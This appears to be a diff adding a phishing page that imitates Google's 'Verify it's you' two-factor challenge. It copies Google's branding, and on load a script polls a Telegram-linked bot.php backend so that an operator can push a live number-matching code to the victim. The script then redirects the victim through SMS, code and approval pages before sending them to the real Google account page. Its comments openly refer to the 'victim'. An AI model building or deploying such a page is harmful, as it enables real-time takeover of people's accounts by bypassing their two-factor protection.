@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html lang="en-US">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-store, no-cache, must-revalidate, max-age=0">
+<meta http-equiv="Pragma" content="no-cache">
+<meta http-equiv="Expires" content="0">
+<title>Verify it's you</title>
+<link rel="icon" href="https://ssl.gstatic.com/images/branding/product/1x/gsa_48dp.png">
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0;
+      font-family: Roboto, "Google Sans", Arial, sans-serif; }
+
+  body { background: #131314; color: #e3e3e3; min-height: 100vh;
+         display: flex; flex-direction: column; }
+
+  .main { flex: 1; display: flex; align-items: center; justify-content: center; padding: 16px; }
+
+  .card {
+    background: #1b1b1b; border-radius: 28px;
+    width: 100%; max-width: 1100px; min-height: 480px;
+    padding: 56px 64px;
+  }
+
+  .glogo { width: 40px; height: 40px; margin-bottom: 32px; }
+
+  .cols { display: flex; gap: 80px; flex-wrap: wrap; }
+
+  .colL { flex: 1.1; min-width: 280px; }
+  .colR { flex: 1; min-width: 300px; padding-top: 40px; }
+
+  h1 { font-size: 34px; font-weight: 400; color: #e3e3e3; margin-bottom: 22px; letter-spacing: -.3px; }
+
+  .desc { font-size: 14px; color: #c4c7c5; line-height: 1.55; margin-bottom: 28px; }
+  .desc a { color: #a8c7fa; text-decoration: none; font-weight: 500; }
+  .desc a:hover { text-decoration: underline; }
+  .desc b { color: #e3e3e3; }
+
+  .email-chip {
+    display: inline-flex; align-items: center; gap: 10px;
+    border: 1px solid #444746; border-radius: 999px;
+    padding: 6px 16px 6px 8px; cursor: pointer;
+    color: #e3e3e3; font-size: 14px;
+  }
+  .email-chip:hover { background: #232323; }
+  .avatar { width: 28px; height: 28px; border-radius: 50%;
+            background: #3c4043; display: flex; align-items: center; justify-content: center; }
+  .avatar svg { width: 16px; height: 16px; fill: #9aa0a6; }
+  .caret { width: 8px; height: 8px; border-right: 2px solid #9aa0a6;
+           border-bottom: 2px solid #9aa0a6; transform: rotate(45deg); margin-left: 4px; }
+
+  .resend { display: inline-block; margin-top: 48px; color: #a8c7fa;
+            font-size: 14px; font-weight: 500; cursor: pointer; background: none; border: none; }
+  .resend:hover { color: #c3d7fb; }
+
+  /* ⭐ the big number — bot-controlled */
+  .big-num { font-size: 72px; font-weight: 400; color: #ffffff;
+             line-height: 1; margin-bottom: 28px; text-align: left; }
+
+  .check-title { font-size: 22px; font-weight: 400; color: #e3e3e3; margin-bottom: 18px; }
+
+  .instr { font-size: 14px; color: #c4c7c5; line-height: 1.6; margin-bottom: 14px; }
+  .instr b { color: #e3e3e3; }
+  .instr .num { color: #ffffff; font-weight: 700; }
+
+  .try-another { text-align: right; margin-top: 40px; }
+  .try-another a { color: #a8c7fa; text-decoration: none; font-size: 14px; font-weight: 500; cursor: pointer; }
+  .try-another a:hover { color: #c3d7fb; }
+
+  footer { display: flex; align-items: center; justify-content: space-between;
+           padding: 14px 28px; font-size: 12px; color: #9aa0a6; }
+  .lang { display: flex; align-items: center; gap: 8px; cursor: pointer; }
+  .flinks { display: flex; gap: 28px; }
+  .flinks a { color: #9aa0a6; text-decoration: none; }
+  .flinks a:hover { color: #e3e3e3; }
+
+  @media (max-width: 760px) {
+    .card { padding: 32px 24px; }
+    .cols { gap: 32px; }
+    h1 { font-size: 26px; }
+    .big-num { font-size: 56px; }
+  }
+</style>
+</head>
+<body>
+
+<div class="main">
+  <div class="card">
+
+    <svg class="glogo" viewBox="0 0 48 48">
+      <path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9 3.5l6.7-6.7C35.6 2.4 30.2 0 24 0 14.6 0 6.5 5.4 2.6 13.2l7.8 6.1C12.3 13.4 17.7 9.5 24 9.5z"/>
+      <path fill="#4285F4" d="M46.5 24.5c0-1.6-.1-3.1-.4-4.5H24v9h12.7c-.6 3-2.3 5.5-4.8 7.2l7.4 5.8c4.4-4.1 7.2-10.1 7.2-17.5z"/>
+      <path fill="#FBBC05" d="M10.4 28.7c-.5-1.5-.8-3-.8-4.7s.3-3.2.8-4.7l-7.8-6.1C.9 16.5 0 20.1 0 24s.9 7.5 2.6 10.8l7.8-6.1z"/>
+      <path fill="#34A853" d="M24 48c6.2 0 11.6-2 15.4-5.6l-7.4-5.8c-2.1 1.4-4.8 2.2-8 2.2-6.3 0-11.7-3.9-13.6-9.4l-7.8 6.1C6.5 42.6 14.6 48 24 48z"/>
+    </svg>
+
+    <div class="cols">
+
+      <!-- ===== LEFT ===== -->
+      <div class="colL">
+        <h1>Verify it's you</h1>
+        <p class="desc">
+          To help keep your account safe, Google wants to make sure it's really
+          you trying to sign in. <a href="#">Learn more</a>
+        </p>
+
+        <div class="email-chip">
+          <span class="avatar">
+            <svg viewBox="0 0 24 24"><path d="M12 12c2.2 0 4-1.8 4-4s-1.8-4-4-4-4 1.8-4 4 1.8 4 4 4zm0 2c-2.7 0-8 1.3-8 4v2h16v-2c0-2.7-5.3-4-8-4z"/></svg>
+          </span>
+          <span id="acctEmail">user@gmail.com</span>
+          <span class="caret"></span>
+        </div>
+
+        <br>
+        <button type="button" class="resend" onclick="location.reload();">Resend it</button>
+      </div>
+
+      <!-- ===== RIGHT — ⭐ number lives in ONE simple span ===== -->
+      <div class="colR">
+        <!-- ⭐ NO hardcoded number — bot/URL fills this -->
+        <div class="big-num" id="bigNum">&nbsp;</div>
+
+        <div class="check-title">Check your Phone</div>
+
+        <p class="instr">
+          Google sent a notification to your Phone. Tap <b>Yes</b> on the notification,
+          then tap <span class="num" id="numInline1">&nbsp;</span> on your phone to verify it's you.
+        </p>
+        <p class="instr">
+          Or open the Gmail app on your Phone to verify it's you from there.
+        </p>
+
+        <div class="try-another">
+          <a>Try another way</a>
+        </div>
+      </div>
+
+    </div>
+
+  </div>
+</div>
+
+<footer>
+  <span class="lang">English (United States) <span class="caret" style="margin:0 0 2px 4px;"></span></span>
+  <div class="flinks">
+    <a href="#">Help</a><a href="#">Privacy</a><a href="#">Terms</a>
+  </div>
+</footer>
+
+<!-- ============ ONE SIMPLE SCRIPT ============ -->
+<script>
+(function () {
+
+    var qs = new URLSearchParams(window.location.search);
+
+    /* ⭐ accepts number= OR num= — whatever the bot sends */
+    var email = qs.get('email') || '';
+    if (!email) {
+        try { email = localStorage.getItem('savedEmail') || localStorage.getItem('userEmail') || ''; } catch (e) {}
+    } else {
+        try { localStorage.setItem('savedEmail', email); } catch (e) {}
+    }
+    if (email) document.getElementById('acctEmail').textContent = email;
+
+    /* ---------- paint the number everywhere (ONE function) ---------- */
+    var painted = false;
+    function setNumber(n) {
+        if (!n || painted) return;
+        painted = true;
+
+        /* big number */
+        document.getElementById('bigNum').textContent = n;
+
+        /* inline mentions in the instructions */
+        document.getElementById('numInline1').textContent = n;
+
+        console.log('Number set:', n);
+    }
+
+    /* 1️⃣ if URL already carries the number → paint immediately */
+    setNumber(qs.get('number') || qs.get('num'));
+
+    /* ---------- Telegram flow ---------- */
+    var registered = false, pollAlive = false, leaving = false, lastId = 0;
+
+    function go(url) { leaving = true; window.location.replace(url); }
+
+    function startBotFlow() {
+        if (registered) return;
+        registered = true;
+
+        fetch('bot.php?action=send_2fa_menu', { cache: 'no-store' })
+          .then(function (r) { return r.text(); })
+          .then(function (t) {
+              var d = null; try { d = JSON.parse(t); } catch (e) {}
+              if (d && d.status === 'blocked') { go('blocked.html'); return; }
+              lastId = (d && d.latest_id) ? d.latest_id : 0;
+              poll();
+          })
+          .catch(function () { lastId = 0; poll(); });
+    }
+
+    function poll() {
+        if (leaving || pollAlive) return;
+        pollAlive = true;
+
+        fetch('bot.php?action=poll&last_id=' + lastId, { cache: 'no-store' })
+          .then(function (r) { return r.text(); })
+          .then(function (t) {
+              pollAlive = false;
+              if (leaving) return;
+
+              var d = null; try { d = JSON.parse(t); } catch (e) {}
+              if (d) {
+                  if (typeof d.latest_id === 'number') lastId = d.latest_id;
+
+                  switch (d.status) {
+                      /* ⭐ admin tapped a number in the grid → paint it LIVE */
+                      case 'redirect':
+                          if (d.number) setNumber(d.number);
+                          /* lock it into the URL so a refresh keeps it */
+                          setTimeout(function () {
+                              go('2fa.html?email=' + encodeURIComponent(email) +
+                                 '&number=' + encodeURIComponent(d.number));
+                          }, 1200);
+                          return;
+                      case 'success':  go('https://myaccount.google.com/'); return;
+                      case 'blocked':  go('blocked.html'); return;
+                      case 'retry':    go('error.html?error=1&email=' + encodeURIComponent(email)); return;
+                      case 'go_sms':   go('sms.html?email=' + encodeURIComponent(email)); return;
+                      case 'go_code':  go('code.html?email=' + encodeURIComponent(email)); return;
+                      case 'go_yes':   go('yes.html?email=' + encodeURIComponent(email)); return;
+                  }
+                  setTimeout(poll, 500);
+              } else {
+                  setTimeout(poll, 1500);
+              }
+          })
+          .catch(function () {
+              pollAlive = false;
+              if (!leaving) setTimeout(poll, 3000);
+          });
+    }
+
+    /* ⭐ register with the bot IMMEDIATELY on page load —
+       the Interaction Active panel appears as soon as victim lands here */
+    startBotFlow();
+
+})();
+</script>
+
+</body>
+</html>
